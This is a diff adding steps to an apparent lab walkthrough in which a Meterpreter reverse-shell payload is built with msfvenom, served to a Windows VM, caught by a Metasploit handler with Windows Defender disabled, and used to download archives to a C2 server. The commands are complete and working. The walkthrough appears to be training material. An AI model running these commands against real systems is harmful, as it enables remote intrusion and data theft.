@@ -162,8 +162,76 @@ Objective: Establish a reverse shell and exfiltrate the compressed archives to y
 
 ## Part A: Reverse Shell Setup
 
-1. Generate a Meterpreter payload for your Windows VM and don’t use port 4444.
+### 1. Generate a Meterpreter payload for your Windows VM and don’t use port 4444.
 > In your Kali VM run the following command
 ```
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<KALI_IP> LPORT=5555 -f exe > exfil.exe
+python3 -m http.server 8000
+```
+
+<img width="640" height="314" alt="Screenshot 2026-10-02 200606" src="https://github.com/user-attachments/assets/4157a62d-1823-4c7a-8d97-a62831b573ba" />
+
+* Use the curl command
+> On Windows Machine
+
+<img width="649" height="158" alt="Screenshot 2026-10-02 200805" src="https://github.com/user-attachments/assets/393343fd-35a4-4952-b49b-2f97bea228a9" />
+
+### 2. Start a listener on your Kali/C2 server
+
+* Open msf console with ``msfconsole -q`` and then input the following series of commands:
 
 ```
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST 10.0.17.47
+set LPORT 5555
+set ExitOnSession false
+exploit -j
+```
+
+<img width="621" height="316" alt="Screenshot 2026-10-02 201328" src="https://github.com/user-attachments/assets/5aecd177-2b1d-434e-9615-0ec0e1293903" />
+
+> 🚨Don't forget to DISABLE Windows Defender🚨
+
+
+### 3. Run the payload on your Windows VM and verify you get a Meterpreter session
+
+
+* Run ``exfil.exe`` on Windows
+
+<img width="244" height="60" alt="Screenshot 2026-10-02 201413" src="https://github.com/user-attachments/assets/739eee42-1b15-4301-8341-2e33eae18292" />
+
+
+* Check to see if the session was created with ``sessions -l``
+
+<img width="620" height="175" alt="Screenshot 2026-10-02 202356" src="https://github.com/user-attachments/assets/88f65944-e1bb-477b-bed2-57be23233377" />
+
+<img width="633" height="80" alt="Screenshot 2026-10-02 202519" src="https://github.com/user-attachments/assets/e0a85e06-45b2-4631-bad9-9cec00d8fd5e" />
+
+> I believe Kali says that a meterpreter session has opened under ``exploit -j`` after the session is created aswell
+
+
+* Start the session using ``sessions -i 1``
+
+<img width="364" height="75" alt="Screenshot 2026-10-02 203608" src="https://github.com/user-attachments/assets/9a2ce490-ab79-4ddb-924d-19fcaeae31b7" />
+
+
+
+## Part B: File Exfiltration
+
+1. Use the download command to transfer each archive from C:\temp\ to your c2 server
+
+```
+download -r C:\\temp\\archives /tmp
+```
+
+<img width="627" height="181" alt="Screenshot 2026-10-02 204150" src="https://github.com/user-attachments/assets/8b98b05d-0129-42a3-b698-0ae6759c4907" />
+
+
+2. Verify each file transferred completely to your c2
+
+```
+ls -la /tmp
+```
+
+<img width="632" height="379" alt="Screenshot 2026-10-02 204322" src="https://github.com/user-attachments/assets/5387a2e3-d60b-4608-9960-114dc5f96d84" />
